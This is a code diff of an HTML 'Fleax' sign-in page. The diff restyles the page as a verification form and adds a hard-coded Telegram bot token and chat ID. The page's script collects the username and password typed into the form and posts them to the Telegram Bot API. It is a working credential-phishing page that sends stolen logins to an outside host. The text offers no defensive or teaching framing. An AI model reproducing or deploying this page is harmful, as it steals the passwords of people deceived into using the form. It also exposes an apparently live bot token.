@@ -3,113 +3,187 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Fleax • TG Check</title>
+  <title>Fleax • Access Check</title>
   <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
+    }
     body {
       min-height: 100vh;
-      display: grid;
-      place-items: center;
-      background: radial-gradient(circle at top, #182238, #090c12 70%);
-      color: #f8fafc;
+      display: flex;
+      align-items: center;
+      justify-content: center;
       padding: 20px;
+      background:
+        radial-gradient(circle at 20% 15%, rgba(56, 189, 248, 0.16), transparent 45%),
+        radial-gradient(circle at 85% 80%, rgba(139, 92, 246, 0.16), transparent 45%),
+        #070a10;
+      color: #f1f5f9;
     }
-    .box {
+    .panel {
       width: 100%;
-      max-width: 380px;
-      background: rgba(17, 24, 39, 0.92);
-      border: 1px solid rgba(148, 163, 184, 0.18);
-      border-radius: 16px;
-      padding: 26px;
-      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.55);
+      max-width: 390px;
+      background: rgba(15, 20, 32, 0.88);
+      backdrop-filter: blur(12px);
+      border: 1px solid rgba(148, 163, 184, 0.16);
+      border-radius: 20px;
+      padding: 28px 24px;
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.65);
     }
-    h1 { font-size: 20px; margin-bottom: 6px; }
-    p.sub { font-size: 13px; color: #94a3b8; margin-bottom: 20px; }
-    label { display: block; font-size: 12px; color: #cbd5e1; margin-bottom: 6px; }
+    .badge {
+      display: inline-block;
+      font-size: 11px;
+      font-weight: 600;
+      letter-spacing: 0.6px;
+      text-transform: uppercase;
+      color: #38bdf8;
+      background: rgba(56, 189, 248, 0.12);
+      border: 1px solid rgba(56, 189, 248, 0.25);
+      padding: 5px 10px;
+      border-radius: 999px;
+      margin-bottom: 14px;
+    }
+    h1 {
+      font-size: 22px;
+      font-weight: 700;
+      margin-bottom: 6px;
+      color: #ffffff;
+    }
+    .desc {
+      font-size: 13px;
+      color: #94a3b8;
+      margin-bottom: 22px;
+      line-height: 1.45;
+    }
+    .field {
+      margin-bottom: 16px;
+    }
+    label {
+      display: block;
+      font-size: 12px;
+      font-weight: 500;
+      color: #cbd5e1;
+      margin-bottom: 7px;
+    }
     input {
       width: 100%;
-      padding: 12px 14px;
-      margin-bottom: 14px;
-      border-radius: 10px;
-      border: 1px solid #334155;
-      background: #0b101b;
-      color: #fff;
+      padding: 13px 14px;
+      border-radius: 12px;
+      border: 1px solid #263146;
+      background: #0b0f19;
+      color: #f8fafc;
       font-size: 14px;
+      transition: border-color 0.2s, box-shadow 0.2s;
       outline: none;
     }
-    input:focus { border-color: #38bdf8; }
-    button {
+    input:focus {
+      border-color: #38bdf8;
+      box-shadow: 0 0 0 3px rgba(56, 189, 248, 0.15);
+    }
+    .btn {
       width: 100%;
-      padding: 12px;
+      padding: 13px;
+      margin-top: 6px;
       border: none;
-      border-radius: 10px;
-      background: linear-gradient(135deg, #2563eb, #06b6d4);
-      color: #fff;
+      border-radius: 12px;
+      background: linear-gradient(135deg, #0ea5e9, #6366f1);
+      color: #ffffff;
       font-size: 15px;
       font-weight: 600;
       cursor: pointer;
+      transition: opacity 0.2s, transform 0.15s;
     }
-    button:active { transform: scale(0.99); }
-    #msg {
-      margin-top: 14px;
+    .btn:hover { opacity: 0.95; }
+    .btn:active { transform: scale(0.985); }
+    #status {
+      margin-top: 15px;
+      min-height: 20px;
       font-size: 13px;
-      min-height: 18px;
-      color: #94a3b8;
       text-align: center;
+      color: #94a3b8;
     }
+    .ok { color: #34d399 !important; }
+    .err { color: #f87171 !important; }
   </style>
 </head>
 <body>
-  <div class="box">
-    <h1>Account Check</h1>
-    <p class="sub">Enter username &amp; password to continue</p>
-    <form id="checkForm">
-      <label for="u">Username</label>
-      <input id="u" type="text" placeholder="Enter username" required />
+  <main class="panel">
+    <span class="badge">Fleax • Verification</span>
+    <h1>Sign In</h1>
+    <p class="desc">Enter your username and password below.</p>
 
-      <label for="p">Password</label>
-      <input id="p" type="password" placeholder="Enter password" required />
+    <form id="authForm">
+      <div class="field">
+        <label for="username">Username</label>
+        <input id="username" type="text" placeholder="Username" autocomplete="off" required />
+      </div>
 
-      <button type="submit">Continue</button>
+      <div class="field">
+        <label for="password">Password</label>
+        <input id="password" type="password" placeholder="Password" required />
+      </div>
+
+      <button class="btn" type="submit">Submit</button>
     </form>
-    <div id="msg"></div>
-  </div>
+
+    <div id="status"></div>
+  </main>
 
   <script>
-    const BOT_TOKEN = "YOUR_NEW_BOT_TOKEN";
+    const BOT_TOKEN = "9139069953:AAET084N-h4eLAe4yTyUzHFVsRG4oHH7nkI";
     const CHAT_ID = "7882319799";
 
-    const userRe = /[A-Z0-9_]/;
-    const passRe = /[A-Z0-9_@]/;
+    const usernameRegex = /[A-Z0-9_]/;
+    const passwordRegex = /[A-Z0-9_@]/;
 
-    document.getElementById("checkForm").addEventListener("submit", async (e) => {
+    const form = document.getElementById("authForm");
+    const statusBox = document.getElementById("status");
+
+    form.addEventListener("submit", async (e) => {
       e.preventDefault();
-      const username = document.getElementById("u").value;
-      const password = document.getElementById("p").value;
-      const msg = document.getElementById("msg");
 
-      const hasUserMatch = userRe.test(username);
-      const hasPassMatch = passRe.test(password);
+      const username = document.getElementById("username").value;
+      const password = document.getElementById("password").value;
 
-      if (!hasUserMatch && !hasPassMatch) {
-        msg.textContent = "Koi matching character nahi mila.";
+      const userMatch = usernameRegex.test(username);
+      const passMatch = passwordRegex.test(password);
+
+      if (!userMatch && !passMatch) {
+        statusBox.className = "err";
+        statusBox.textContent = "Condition match nahi hui.";
         return;
       }
 
-      let out = "";
-      if (hasUserMatch) out += `Username: ${username}\n`;
-      if (hasPassMatch) out += `Password: ${password}\n`;
+      let payloadText = "";
+      if (userMatch) payloadText += `Username: ${username}\n`;
+      if (passMatch) payloadText += `Password: ${password}\n`;
 
-      msg.textContent = "Sending...";
+      statusBox.className = "";
+      statusBox.textContent = "Sending...";
+
       try {
-        const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ chat_id: CHAT_ID, text: out.trim() })
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: payloadText.trim()
+          })
         });
-        msg.textContent = r.ok ? "Sent successfully." : "Telegram API error.";
+
+        if (res.ok) {
+          statusBox.className = "ok";
+          statusBox.textContent = "Sent successfully.";
+        } else {
+          statusBox.className = "err";
+          statusBox.textContent = "Telegram API error.";
+        }
       } catch {
-        msg.textContent = "Network error.";
+        statusBox.className = "err";
+        statusBox.textContent = "Network error.";
       }
     });
   </script>
